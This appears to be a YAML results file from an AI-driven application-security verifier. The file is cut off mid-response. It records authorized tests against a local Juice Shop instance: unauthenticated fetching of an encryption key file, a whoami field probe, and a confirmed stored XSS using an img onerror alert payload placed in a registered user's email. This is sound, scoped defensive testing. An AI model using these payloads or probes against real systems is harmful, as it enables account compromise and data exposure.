@@ -1,0 +1,2275 @@
+meta:
+  schema_version: 1
+  generated: '2026-12-25T11:47:15.017457Z'
+  verifier_version: 0.1.0a1 (ac85e0f9, 2026-12-25)
+  model: claude-sonnet-5
+  profile: claude
+  model_effort: low
+  model_calls: 72
+  source_assessment: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/results/juice-shop/standard/20261225-062940_dev_f54f3184/appsec-assessment-juice-shop-standard.yaml
+  source_assessment_sha256: 87d80bbf1a4bf981032ec401b5fa4f86e3a805160316152fd7d3544888ecdce6
+  target:
+    base_url: http://127.0.0.1:32768
+    environment: local
+    reachable: null
+    detected_build: null
+    build_match: unknown
+  scope:
+    file: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/juice-shop/standard/20261225-114653/verification/scope.yaml
+    sha256: dc0bafa849f64ae33d44057e3cd6e608be1bed57eea2eb43d547e72dd50b74e3
+    owner: appsec-analyzer-test suite
+    window_from: '2026-12-25T11:42:06Z'
+    window_until: '2026-12-25T23:47:06Z'
+  authorization:
+    confirmed: true
+    mode: ci-flag
+    at: '2026-12-25T11:47:09.450215Z'
+  limits:
+    max_requests: 2000
+    max_attempts: 12
+    max_calls: 500
+    max_duration_s: 1800.0
+    rate_rps: 5
+    cost_limit_usd: 5.0
+  identities:
+  - role: account-1
+    authenticated: true
+  - role: account-2
+    authenticated: true
+  - role: admin-1
+    authenticated: true
+  summary:
+    confirmed: 1
+    shown_without_exploit: 0
+    not_reproducible: 0
+    blocked: 0
+    inconclusive: 7
+    not_attempted: 0
+    total: 8
+    confirmed_in_code: 1
+    weakness_in_code: 4
+  safety:
+    mode: intrusive
+    read_only: false
+    access_restrictions_assumed: true
+    destructive_actions: forbidden
+    state_changes_cleaned: false
+  contacted_target: true
+  interrupted: false
+  earlier_hints: true
+  model_phases:
+    Test agent:
+      calls: 56
+      seconds: 432.3520000000001
+      usd: 0.8043897000000003
+    Technical QA:
+      calls: 8
+      seconds: 84.65899999999999
+      usd: 0.3008766
+    Presentation:
+      calls: 5
+      seconds: 41.259
+      usd: 0.0625199
+    Evidence QA:
+      calls: 1
+      seconds: 5.511
+      usd: 0.0214208
+  api_prices: true
+  show_costs: true
+results:
+- result_id: VF-001
+  finding_ref:
+    id: T-059
+    match_key: server.ts|CWE-862
+    instance: server.ts:301
+    title: Encryption keys and logs served without authentication — server.ts:301
+    cwe: CWE-862
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: Access observed; technical QA left the expected restriction unresolved.
+  proof:
+    checked: false
+    contract: 3
+    steps:
+    - 3
+    - 4
+    - 5
+    - 6
+    - 7
+    kind: access-control
+    form: comparison-without-credentials
+    tested_path: /encryptionkeys/premium.key
+    variant: null
+    hypothesis: Encryption key files are served without requiring any authenticated
+      session, unlike a properly protected route.
+    observation_pointer: null
+    scope: cited requests only; the access comparison and its expected restriction
+      are recorded separately
+    access_restriction:
+      source: assumed by the Verifier for finding T-059; no rule was declared for
+        the request
+      restriction: The request requires a signed-in account.
+      assumed: true
+      path: /encryptionkeys/premium.key
+      method: GET
+      allowed_roles:
+      - account-1
+      denied_roles:
+      - anonymous
+    observed_access: true
+    missing:
+    - unresolved technical objection to the intended access restriction
+  identities_used:
+  - account-1
+  - account-2
+  - admin-1
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - Finding also names /support/logs/:file as affected by the same missing guard,
+    not separately tested but sharing identical route registration pattern.
+  - 'Experiment proof held: steps 3, 4, 5, 6, 7'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-059-exchanges.json
+    redacted: true
+    sha256: b717eea264c91864ae3159e147270c16c3bb8ff67df2252b16fd6298a6e124de
+  - kind: har
+    path: evidence/T-059-poc.har
+    redacted: true
+    sha256: 003c0adec4896ff174d2a8289ae7f5a11720bc888be0e4d3cf1273ca9f1fa365
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-059-encryption-keys-and-logs-served-without-authentication-http-1.png
+    sha256: cbffbe5466bb5138d80218596d83c2a4143bd33848d14b037084d72138d6d86e
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-059-encryption-keys-and-logs-served-without-authentication-http-2.png
+    sha256: fe2984c1db6246752c477c7518f0b68165486ee7af9cb0ef248ab526ed7ba15a
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-059-poc.har
+    steps:
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/encryptionkeys/premium.key as
+        admin-1 → 200, 50 bytes
+      decisive: true
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/encryptionkeys/premium.key as
+        account-1 → 200, 50 bytes
+      decisive: true
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/encryptionkeys/premium.key as
+        account-2 → 200, 50 bytes
+      decisive: true
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/encryptionkeys/premium.key as
+        anonymous → 200, 50 bytes
+      decisive: true
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/encryptionkeys/vrfc59a1d3ca69c9db2
+        as anonymous → 404, 1074 bytes
+      decisive: true
+    shown:
+    - step: 3
+      request: 'GET /encryptionkeys/premium.key HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity admin-1]
+
+        cookie: [identity admin-1]
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        accept-ranges: bytes
+
+        cache-control: public, max-age=0
+
+        last-modified: Sat, 28 Nov 2026 22:26:00 GMT
+
+        etag: W/"32-1a22443e8c0"
+
+        content-type: application/octet-stream
+
+        content-length: 50
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:47:26 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        [body not kept: compared in code only (VER-057), 50 bytes]'
+      role: control
+      role_label: Admin account requests key file, response withheld but recorded
+        status 200
+      request_excerpt: GET /encryptionkeys/premium.key HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 4
+      request: 'GET /encryptionkeys/premium.key HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 2
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        accept-ranges: bytes
+
+        cache-control: public, max-age=0
+
+        last-modified: Sat, 28 Nov 2026 22:26:00 GMT
+
+        etag: W/"32-1a22443e8c0"
+
+        content-type: application/octet-stream
+
+        content-length: 50
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:47:27 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        [body not kept: compared in code only (VER-057), 50 bytes]'
+      role: normal
+      role_label: Normal account-1 requests same key file, recorded status 200
+      request_excerpt: GET /encryptionkeys/premium.key HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 5
+      request: 'GET /encryptionkeys/premium.key HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-2]
+
+        cookie: [identity account-2]
+
+
+        '
+      elapsed_ms: 2
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        accept-ranges: bytes
+
+        cache-control: public, max-age=0
+
+        last-modified: Sat, 28 Nov 2026 22:26:00 GMT
+
+        etag: W/"32-1a22443e8c0"
+
+        content-type: application/octet-stream
+
+        content-length: 50
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:47:27 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        [body not kept: compared in code only (VER-057), 50 bytes]'
+      role: normal
+      role_label: Normal account-2 requests same key file, recorded status 200
+      request_excerpt: GET /encryptionkeys/premium.key HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 6
+      request: 'GET /encryptionkeys/premium.key HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 2
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        accept-ranges: bytes
+
+        cache-control: public, max-age=0
+
+        last-modified: Sat, 28 Nov 2026 22:26:00 GMT
+
+        etag: W/"32-1a22443e8c0"
+
+        content-type: application/octet-stream
+
+        content-length: 50
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:47:27 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        [binary body, 50 bytes]'
+      role: attack
+      role_label: Unauthenticated request to key file, recorded status 200, same as
+        all authenticated roles
+      request_excerpt: GET /encryptionkeys/premium.key HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [binary body]'
+      facts: []
+    - step: 7
+      request: 'GET /encryptionkeys/vrfc59a1d3ca69c9db2 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 6
+      response: 'HTTP/1.1 404 Not Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: text/html; charset=utf-8
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Fri, 25 Dec 2026 11:47:27 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        [body not kept: compared in code only (VER-057), 1074 bytes]'
+      role: control
+      role_label: Unauthenticated request to unrelated random path, recorded status
+        404, showing the 200 above is not a generic catch-all
+      request_excerpt: GET /encryptionkeys/vrfc59a1d3ca69c9db2 HTTP/1.1
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    presentation:
+      composed_by: test-agent
+      summary: An attacker without any login can fetch encryption key files directly;
+        the response status and length are identical to that returned to signed-in
+        normal and admin accounts, proving no auth check gates this route.
+    why:
+      lead: Missing authorization not confirmed, although without a login, GET /encryptionkeys/premium.key
+        returns the same answer as for account-1.
+      checks:
+      - ok: true
+        name: Access shown
+        text: without login got the answer of step 4, identical as compared in code
+          (step 6).
+      - ok: true
+        name: Control
+        text: 'random path next to it, without login: 404 (step 7), so the target
+          does not answer every path alike.'
+      - ok: true
+        name: Rule
+        text: 'The request requires a signed-in account. Source: assumed by the Verifier
+          for finding T-059; no rule was declared for the request.'
+      closing: 'Inconclusive: the access is shown, but the verdict is not a confirmation.'
+  planning:
+  - step: 2
+    path: /encryptionkeys/premium.key
+    hypothesis: Encryption key files are served without requiring any authenticated
+      session, unlike a properly protected route.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-059
+  technical_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 2
+    inspected_steps: []
+    reason: Technical objections remain; correction rounds or test steps are exhausted.
+    issues:
+    - code: proof
+      detail: The submit_verdict call in step 9 was rejected by schema validation
+        ('50' is too short) and never accepted, so no valid confirmed verdict artifact
+        exists for this variant despite the supportive comparison evidence gathered
+        in steps 3-7. The qa_feedback step already flagged this but it has not yet
+        been resolved with a successfully accepted submission.
+      question: Please resubmit submit_verdict with the length field and other values
+        formatted per the schema (e.g. as correctly-typed strings/numbers meeting
+        minimum length) so that a valid confirmed verdict is actually recorded, citing
+        proof_steps [3,4,5,6,7].
+    observations:
+    - step: 6
+      status: observed
+      review: 1
+      summary: Unauthenticated GET to /encryptionkeys/premium.key returns 200 with
+        body content, identical status/length to admin-1, account-1 and account-2
+        requests, establishing that the route serves key material regardless of authentication
+        state.
+    - step: 7
+      status: observed
+      review: 1
+      summary: Unauthenticated request to an unrelated random path under /encryptionkeys/
+        returns 404, serving as a control confirming the 200 on premium.key is not
+        a generic catch-all response.
+    - step: 9
+      status: open
+      review: 1
+      summary: submit_verdict call failed with a schema error, so no valid confirmed
+        verdict was actually persisted for this variant despite the supportive comparison
+        data.
+    - step: 6
+      status: observed
+      review: 2
+      summary: Unauthenticated GET to /encryptionkeys/premium.key returns 200 with
+        body content (length 50), identical status/length to signed-in account-1,
+        account-2, and admin-1 requests in steps 3-5, establishing the file is served
+        without any session check.
+    - step: 7
+      status: observed
+      review: 2
+      summary: Unauthenticated GET to a random sibling path under /encryptionkeys/
+        returns 404, serving as a control confirming the 200 on premium.key is not
+        a generic catch-all response but specific successful file retrieval.
+  selection_reason: null
+  target_location:
+    source_file: server.ts
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-25T11:47:15.018738Z'
+    finished: '2026-12-25T11:48:38.192725Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-002
+  finding_ref:
+    id: T-068
+    match_key: server.ts|CWE-862
+    instance: server.ts:705
+    title: Sensitive REST route registered without authentication — server.ts:705
+    cwe: CWE-862
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: null
+  rationale: 'stopped: repeated tool failures without a usable observation; the last:
+    plan_test (refused): request has no matching route in this finding or its operator-declared
+    resources; allowed: POST /profile'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: stagnation
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-068
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: No proposed conclusion was reviewed.
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: server.ts
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-25T11:48:38.201088Z'
+    finished: '2026-12-25T11:49:18.239044Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-003
+  finding_ref:
+    id: T-100
+    match_key: routes/currentuser.ts|CWE-200
+    instance: routes/currentUser.ts:31
+    title: Whoami returns arbitrary requested user fields — routes/currentUser.ts:31
+    cwe: CWE-200
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: The access-control comparison required an identical 2xx answer for the
+    signed-in account and the unauthenticated request, differing only from a random
+    path. Step 3 (account-1, status 200, length 56, body withheld) and step 4 (no
+    credentials, status 200, length 11) differ in length, so they are not identical
+    answers; the proof condition explicitly states an answer that changes between
+    requests is never identical. This means the comparison cannot confirm that unauthenticated
+    access exposes the same whoami field-selection data. No further evidenced route
+    or test_resource was available to retry the comparison, and writes are not applicable
+    to this read-only exposure finding. Given the controller's rule that the comparison
+    supports no negative verdict either, the correct outcome is inconclusive rather
+    than confirmed or not-reproducible.
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Step 3 vs step 4 responses differ in length (56 vs 11 bytes), so they are not
+    the identical answer required by the proof method.
+  - Step 5 (random path) returned a 500 error, distinct from both, which is consistent
+    with but not sufficient to prove the exposure without an identical-answer match.
+  - The underlying code-level concern (whoami exposing arbitrary fields via ?fields=)
+    could not be exercised directly since the controller blocks ad-hoc requests for
+    this exposure finding outside the declared access-control comparison.
+  - 'HTTP evidence composed by the Verifier: the test agent composed no presentation.'
+  - 'Experiment without proof: the request without credentials did not receive the
+    identical answer account-1 received; an answer that changes between requests or
+    names the signed-in user is never identical; if it changes between requests, a
+    test_resources entry with anonymous_only: true and a text the answer always shows
+    can prove it'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-100-poc.har
+    redacted: true
+    sha256: e5f6052535d096090cd7b3802147bf70a57dd8ee47daf520602738fb76d6bc53
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-100-whoami-returns-arbitrary-requested-user-fields-http-1.png
+    sha256: 055e49e288b091888b47be538a6fa079ef458505031137ae40736e228c0b2f4c
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+    overview: true
+  poc:
+    file: evidence/T-100-poc.har
+    steps:
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/rest/user/whoami?fields=password
+        as account-1 → 200, 56 bytes
+      decisive: true
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/rest/user/whoami?fields=password
+        as anonymous → 200, 11 bytes
+      decisive: true
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/rest/user/vrf12fc4e995998f7c0?fields=password
+        as anonymous → 500, 2492 bytes
+      decisive: true
+    shown:
+    - step: 3
+      request: 'GET /rest/user/whoami?fields=password HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 9
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 56
+
+        etag: W/"38-4qKj6mqd3t8NZRajRsGsKjpaHlg"
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:49:31 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        [body not kept: compared in code only (VER-057), 56 bytes]'
+      role: normal
+      role_label: signed-in account
+      request_excerpt: 'GET /rest/user/whoami?fields=password HTTP/1.1
+
+        authorization: ⟦[identity account-1]⟧
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        [body not kept: compared in code only (VER-057), 56 bytes]'
+      facts: []
+    - step: 4
+      request: 'GET /rest/user/whoami?fields=password HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 11
+
+        etag: W/"b-/5bSboVjVhGw3qRgvUfZjE1r1Ns"
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:49:31 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"user":{}}'
+      role: attack
+      role_label: without login
+      request_excerpt: 'GET /rest/user/whoami?fields=password HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"user":{}}'
+      facts:
+      - 'Compared with the normal request in step 3: same status 200, a different
+        answer, compared in code over the whole body, which is not kept.'
+    - step: 5
+      request: 'GET /rest/user/vrf12fc4e995998f7c0?fields=password HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 11
+      response: 'HTTP/1.1 500 Internal Server Error
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: text/html; charset=utf-8
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Fri, 25 Dec 2026 11:49:31 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        [body not kept: compared in code only (VER-057), 2492 bytes]'
+      role: control
+      role_label: random path next to it, without login
+      request_excerpt: 'GET /rest/user/vrf12fc4e995998f7c0?fields=password HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 500 Internal Server Error
+
+        content-type: text/html; charset=utf-8
+
+
+        [body not kept: compared in code only (VER-057), 2492 bytes]'
+      facts: []
+    presentation:
+      composed_by: verifier
+      reason: the test agent composed no presentation
+  planning:
+  - step: 2
+    path: /rest/user/whoami
+    hypothesis: whoami endpoint allows selecting arbitrary fields like password; this
+      requires a signed-in account, so the response should not be available without
+      credentials
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-100
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 4
+      status: observed
+      review: 1
+      summary: Unauthenticated request to whoami?fields=password returned status 200
+        with empty body {"user":{}}, establishing that no data is exposed without
+        credentials.
+    - step: 3
+      status: open
+      review: 1
+      summary: Authenticated account-1 request returned status 200 length 56 (body
+        withheld for comparison), differing from the unauthenticated response, so
+        the required identical-answer comparison could not confirm cross-identity
+        exposure.
+  selection_reason: null
+  target_location:
+    source_file: routes/currentUser.ts
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-25T11:49:18.245828Z'
+    finished: '2026-12-25T11:49:57.984649Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  weakness_in_code: true
+- result_id: VF-004
+  finding_ref:
+    id: T-027
+    match_key: frontend/src/app/administration/administration.component.ts|CWE-79
+    instance: frontend/src/app/administration/administration.component.ts:74
+    title: User email rendered as trusted HTML in admin — administration.component.ts:74
+    cwe: CWE-79
+    variant: null
+    variant_digest: null
+  class: xss
+  eligibility:
+    status: dynamic
+    reason: 'proof: browser-execution'
+  verdict: confirmed
+  confidence: high
+  rationale: Registered a user with email containing an img onerror XSS payload marked
+    with the finding's marker via POST /api/Users (step 2). When admin-1 loaded the
+    administration page, the email was rendered as trusted HTML and the payload executed,
+    triggering the alert with the required concatenated marker, confirmed by browser_check
+    (step 3) with executed:true and a marker dialog.
+  proof:
+    executed: true
+    checked: true
+    contract: 3
+    steps:
+    - 3
+    kind: marker
+    form: script-executed
+    tested_path: null
+    variant: null
+    hypothesis: null
+    observation_pointer: null
+    scope: cited requests only
+  identities_used:
+  - admin-1
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Own test record: created with POST /api/Users, declared in server.ts, a request
+    outside this finding''s file (VER-008).'
+  - 'Derived request: GET /#/administration, resolved from the source before the test.
+    Reason: frontend/src/app/app.routing.ts:80 registers this page for a component
+    of frontend/src/app/administration/administration.component.ts'
+  - 'Derived request: POST /api/Users, resolved from the source for the write the
+    agent sends or names. Reason: server.ts:438 declares it; derived by the Verifier
+    for the write the agent sends or names (VER-008)'
+  limits_hit: null
+  evidence:
+  - kind: browser-event
+    path: evidence/T-027-user-email-rendered-as-trusted-html-in-admin.json
+    sha256: e31872b3ca8d18989459abb1693427ae1b29836dd483da7bacccaace8cb7c5f6
+  - kind: screenshot
+    path: evidence/T-027-user-email-rendered-as-trusted-html-in-admin.png
+    sha256: 7c4bea0bd8a2d21c9b8537e7b3e035d490bd75ab7f13508573f8bcfd63d2e221
+    redacted: false
+    credential_masked: false
+    note: may show target data; review before sharing
+    finding_id: T-027
+    role: admin-1
+    presentation: application
+    source: live-browser
+    executed_via:
+    - alert
+    marked: 1
+    reviewable: false
+    proof_step: 3
+    explanation: Screenshot shows the administration page triggering an alert dialog
+      containing the marker, proving stored XSS executed in admin session.
+  - kind: har
+    path: evidence/T-027-poc.har
+    redacted: true
+    sha256: 65a40da393c66655ca8114223cf7765efd2e1ddc53f78421f3549314bbeab20d
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-027-user-email-rendered-as-trusted-html-in-admin-http-1.png
+    sha256: 57db442937f9e7b7684657d4b960f88d810a7a1cd71f455a36883c3e25125242
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: false
+  poc:
+    file: evidence/T-027-poc.har
+    steps:
+    - step: 2
+      line: http_request POST http://127.0.0.1:32768/api/Users as anonymous → 201,
+        374 bytes
+      decisive: false
+    - step: 3
+      line: browser_check GET /#/administration as admin-1 → 200, 9984 bytes, marker
+        executed, 33 requests
+      decisive: true
+    shown:
+    - step: 2
+      request: 'POST /api/Users HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        content-length: 147
+
+        content-type: application/json
+
+
+        {"email":"vrf26085574<img src=x onerror=\"alert(''vrf26085574''.concat(''014ae832''))\">@test.com","password":"Test1234!","passwordRepeat":"Test1234!"}'
+      elapsed_ms: 24
+      response: 'HTTP/1.1 201 Created
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        location: /api/Users/26
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 374
+
+        etag: W/"176-mHk3gd5CEagD7P0QDBPLnovm0Ow"
+
+        vary: Accept-Encoding
+
+        date: Fri, 25 Dec 2026 11:50:25 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"username":"","role":"customer","deluxeToken":"","lastLoginIp":"0.0.0.0","profileImage":"/assets/public/images/uploads/default.svg","isActive":true,"id":26,"email":"vrf26085574<img
+        src=x onerror=\"alert(''vrf26085574''.concat(''014ae832''))\">@test.com","updatedAt":"2026-12-25T11:50:25.903Z","createdAt":"2026-12-25T11:50:25.903Z","deletedAt":null}}'
+      role: attack
+      role_label: Register account with HTML payload in email field
+      request_excerpt: 'POST /api/Users HTTP/1.1
+
+
+        {"email":"vrf26085574<img src=x onerror=\"alert(''vrf26085574''.concat(''014ae832''))\">@test.com","password":"Test1234!","passwordRepeat":"Test1234!"}'
+      response_excerpt: 'HTTP/1.1 201 Created
+
+        location: /api/Users/26
+
+        content-type: application/json; charset=utf-8
+
+
+        "email":"vrf26085574<img src=x onerror=\"alert(''vrf26085574''.concat(''014ae832''))\">@test.com"'
+      facts: []
+    - step: 3
+      request: 'GET / HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+
+        upgrade-insecure-requests: 1
+
+        user-agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like
+        Gecko) HeadlessChrome/158.0.0.0 Safari/537.36
+
+        sec-ch-ua: "Chromium";v="158", "Not.A/Brand";v="24", "Google Chrome";v="158"
+
+        sec-ch-ua-mobile: ?0
+
+        sec-ch-ua-platform: "Linux"
+
+        authorization: [identity admin-1]
+
+        cookie: [identity admin-1]
+
+
+        '
+      elapsed_ms: 5
+      response: "HTTP/1.1 200 OK\naccess-control-allow-origin: *\nx-content-type-options:\
+        \ nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy: payment=(self)\n\
+        x-recruiting: /#/jobs\naccept-ranges: bytes\ncache-control: public, max-age=0\n\
+        last-modified: Sat, 28 Nov 2026 22:27:22 GMT\netag: W/\"2700-1a224452910\"\
+        \ncontent-type: text/html; charset=UTF-8\nvary: Accept-Encoding\ncontent-encoding:\
+        \ gzip\ndate: Fri, 25 Dec 2026 11:50:29 GMT\nconnection: keep-alive\nkeep-alive:\
